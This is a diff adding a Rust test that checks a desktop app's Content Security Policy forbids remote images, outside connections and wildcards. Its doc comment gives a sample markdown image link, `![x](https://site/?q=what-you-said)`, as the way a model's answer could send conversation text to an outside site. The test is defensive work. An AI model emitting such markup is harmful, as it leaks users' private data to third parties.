@@ -33,3 +33,30 @@ fn tray_icons_exist_at_44_pixels() {
         }
     }
 }
+
+/// Answers are text, but a model could still write `![x](https://site/?q=what-you-said)`:
+/// the CSP is what keeps that picture, and any other request, from leaving the computer.
+#[test]
+fn csp_blocks_remote_images_and_connections() {
+    let conf = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("tauri.conf.json");
+    let v: serde_json::Value =
+        serde_json::from_str(&std::fs::read_to_string(conf).unwrap()).unwrap();
+    let csp = v["app"]["security"]["csp"].as_str().unwrap();
+    assert_eq!(
+        csp,
+        "default-src 'self'; style-src 'self'; font-src 'self'; img-src 'self' data:; script-src 'self'; connect-src ipc: http://ipc.localhost"
+    );
+    let rules: Vec<&str> = csp.split(';').map(str::trim).collect();
+    assert!(rules.contains(&"img-src 'self' data:"));
+    assert!(rules.contains(&"connect-src ipc: http://ipc.localhost"));
+    for r in &rules {
+        for word in r.split_whitespace().skip(1) {
+            assert!(
+                !matches!(word, "http:" | "https:"),
+                "no scheme wildcard: {r}"
+            );
+            assert!(word != "data:" || r.starts_with("img-src"), "{r}");
+            assert!(!word.contains('*'), "no wildcard: {r}");
+        }
+    }
+}
